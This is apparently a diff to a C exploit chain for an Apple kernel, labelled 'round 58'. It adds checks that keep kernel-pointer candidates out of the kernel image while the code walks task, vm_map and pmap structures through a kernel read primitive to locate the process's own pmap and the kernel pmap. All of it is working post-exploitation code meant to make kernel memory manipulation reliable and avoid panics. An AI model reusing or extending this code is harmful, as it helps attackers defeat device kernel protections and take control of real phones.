@@ -187,17 +187,38 @@ static bool ds_user_map_links_ok(uint64_t map) {
     return true;
 }
 
-static bool ds_pmap_root_pair_ok(uint64_t pmap, uint64_t *out_bias, const char **why) {
+// ── kernel image guard (round 58) ────────────────────────────────────────
+//
+// The four 2026-12-07 panics faulted at kernel_image + 0x12C7000..0x12CC400 —
+// unmapped segment-gap holes INSIDE the image proper (pc/lr identical across all
+// four boots; far always 8-aligned, i.e. a root-slot or field read). No real map,
+// pmap, or root table lives inside the image: the device self-pmap's root sat at
+// kernel_base + 0x29400E40 (~658 MB, boot-allocated static region). Every candidate
+// pointer that is about to be dereferenced is refused when it lands in the image.
+#define DS_IMAGE_MAX 0x4000000ULL   // 64 MiB — the T8015 image proper is ~40-60 MiB
+
+static bool ds_in_kernel_image(uint64_t p, uint64_t kernel_base) {
+    return kernel_base != 0 && p >= kernel_base && p < kernel_base + DS_IMAGE_MAX;
+}
+
+static bool ds_pmap_root_pair_ok(uint64_t pmap, uint64_t kernel_base,
+                                 uint64_t *out_bias, const char **why) {
     *why = "implausible";
     if (!ds_kaddr_plausible(pmap)) { return false; }
+    // Round 58: refuse an image-internal candidate BEFORE it is dereferenced — the
+    // panics dereferenced stale candidates that landed in image segment-gap holes.
+    *why = "candidate inside the kernel image";
+    if (ds_in_kernel_image(pmap, kernel_base)) { return false; }
     uint64_t tte = ds_read_ptr_checked(pmap + 0x00, "pmap.tte");
     uint64_t ttep = ds_read_ptr_checked(pmap + 0x08, "pmap.ttep");
     DS_LOG("chain: pmap %#llx tte %#llx ttep %#llx",
            (unsigned long long)pmap, (unsigned long long)tte, (unsigned long long)ttep);
     *why = "tte not a kernel VA";
     if (!ds_kernel_va(tte)) { return false; }
-    *why = "ttep zero";
-    if (ttep == 0) { return false; }
+    *why = "tte inside the kernel image";
+    if (ds_in_kernel_image(tte, kernel_base)) { return false; }
+    *why = "ttep not a DRAM physical address";
+    if (!ds_physmap_pa_in_dram(ttep)) { return false; }
     *why = "bias/page";
     if (tte <= ttep) { return false; }
     const uint64_t bias = tte - ttep;
@@ -217,7 +238,7 @@ static bool ds_pmap_root_pair_ok(uint64_t pmap, uint64_t *out_bias, const char *
 }
 
 static uint64_t ds_resolve_pmap(const ds_branch *branch, uint64_t task,
-                                uint64_t *out_bias) {
+                                uint64_t kernel_base, uint64_t *out_bias) {
     for (size_t m = 0; m < ds_task_map_count; m++) {
         if (ds_krw_faulted) { return 0; }
         const uint64_t map_off = ds_task_map_candidates[m];
@@ -227,6 +248,9 @@ static uint64_t ds_resolve_pmap(const ds_branch *branch, uint64_t task,
                    (unsigned long long)map_off, (unsigned long long)map);
             continue;
         }
+        // Round 58: a map candidate inside the image is a stale pointer — the image
+        // has unmapped segment-gap holes (the four 2026-12-07 panics).
+        if (ds_in_kernel_image(map, kernel_base)) { continue; }
         if (!ds_user_map_links_ok(map)) { continue; }
 
         for (size_t p = 0; p < ds_map_pmap_count; p++) {
@@ -234,7 +258,7 @@ static uint64_t ds_resolve_pmap(const ds_branch *branch, uint64_t task,
             const uint64_t pmap = ds_read_ptr_checked(map + ds_map_pmap_candidates[p], "map.pmap");
             const char *why = "";
             uint64_t bias = 0;
-            if (ds_pmap_root_pair_ok(pmap, &bias, &why)) {
+            if (ds_pmap_root_pair_ok(pmap, kernel_base, &bias, &why)) {
                 DS_LOG("chain: pmap %#llx ACCEPTED (map@0x%llx pmap@+0x%llx, root bias %#llx)",
                        (unsigned long long)pmap, (unsigned long long)map_off,
                        (unsigned long long)ds_map_pmap_candidates[p], (unsigned long long)bias);
@@ -290,10 +314,13 @@ typedef struct ds_pmap_candidate {
 /// root can be a full page, for which the selector's first pick, subpage_l1, is the
 /// WRONG read and walks garbage; with the round-55 DRAM-window validation a wrong
 /// geometry fails safely instead of panicking). Only a true kernel pmap passes.
-static bool ds_test_kernel_pmap(uint64_t pmap, uint64_t bias, uint64_t probe_va,
-                                ds_pmap_candidate *out) {
+static bool ds_test_kernel_pmap(uint64_t pmap, uint64_t kernel_base, uint64_t bias,
+                                uint64_t probe_va, ds_pmap_candidate *out) {
     uint64_t root_va = ds_read_ptr_checked(pmap + 0x00, "pmap.tte");
     if (!ds_kernel_va(root_va)) { return false; }
+    // Round 58: pair_ok refuses an image-internal root first; this is defense in
+    // depth before the alias walk dereferences root_va + index*8.
+    if (ds_in_kernel_image(root_va, kernel_base)) { return false; }
 
     const ds_geometry *candidates[2] = { &ds_geometry_subpage_l1, &ds_geometry_full_l1 };
     const ds_geometry *geometry = NULL;
@@ -314,13 +341,15 @@ static bool ds_test_kernel_pmap(uint64_t pmap, uint64_t bias, uint64_t probe_va,
 /// inside the kernel VA range, start < end — vm_map.h:207-212 — the kernel map is
 /// the ONLY map whose links cover kernel VAs), and the pmap hop by the (tte, ttep)
 /// pair plus the full alias proof deciding.
-static bool ds_kernel_task_scan(uint64_t task, uint64_t probe_va,
+static bool ds_kernel_task_scan(uint64_t task, uint64_t kernel_base, uint64_t probe_va,
                                 ds_pmap_candidate *out) {
     for (size_t m = 0; m < ds_task_map_count; m++) {
         if (ds_krw_faulted) { return false; }
         const uint64_t map_off = ds_task_map_candidates[m];
         const uint64_t map = ds_read_ptr_checked(task + map_off, "task.map");
         if (!ds_kaddr_plausible(map)) { continue; }
+        // Round 58: a stale map candidate inside the image is never dereferenced.
+        if (ds_in_kernel_image(map, kernel_base)) { continue; }
         const uint64_t start = ds_read_or_zero(map + 0x20);
         const uint64_t end = ds_read_or_zero(map + 0x28);
         DS_LOG("chain: task %#llx map@0x%llx %#llx links start %#llx end %#llx",
@@ -333,13 +362,13 @@ static bool ds_kernel_task_scan(uint64_t task, uint64_t probe_va,
             const uint64_t pmap = ds_read_ptr_checked(map + ds_map_pmap_candidates[p], "map.pmap");
             const char *why = "";
             uint64_t bias = 0;
-            if (!ds_pmap_root_pair_ok(pmap, &bias, &why)) {
+            if (!ds_pmap_root_pair_ok(pmap, kernel_base, &bias, &why)) {
                 DS_LOG("chain: kernel pmap@+0x%llx = %#llx rejected (%s)",
                        (unsigned long long)ds_map_pmap_candidates[p],
                        (unsigned long long)pmap, why);
                 continue;
             }
-            if (ds_test_kernel_pmap(pmap, bias, probe_va, out)) { return true; }
+            if (ds_test_kernel_pmap(pmap, kernel_base, bias, probe_va, out)) { return true; }
         }
     }
     return false;
@@ -374,7 +403,7 @@ static bool ds_find_kernel_pmap(uint64_t self_task,
                        (unsigned long long)link_off, (unsigned long long)next);
                 break;
             }
-            if (ds_kernel_task_scan(next, probe_va, out)) { return true; }
+            if (ds_kernel_task_scan(next, kernel_base, probe_va, out)) { return true; }
             cur = next;
         }
         if (ds_krw_faulted) { return false; }
@@ -402,7 +431,7 @@ int ds_chain_resolve(const ds_branch *branch, uint64_t kernel_base, ds_chain_res
     out->self_task = task;
 
     uint64_t bias = 0;
-    const uint64_t self_pmap = ds_resolve_pmap(branch, task, &bias);
+    const uint64_t self_pmap = ds_resolve_pmap(branch, task, kernel_base, &bias);
     if (!ds_kaddr_plausible(self_pmap)) { return DS_RC_CHAIN; }
     out->self_pmap = self_pmap;
     out->bias = bias;
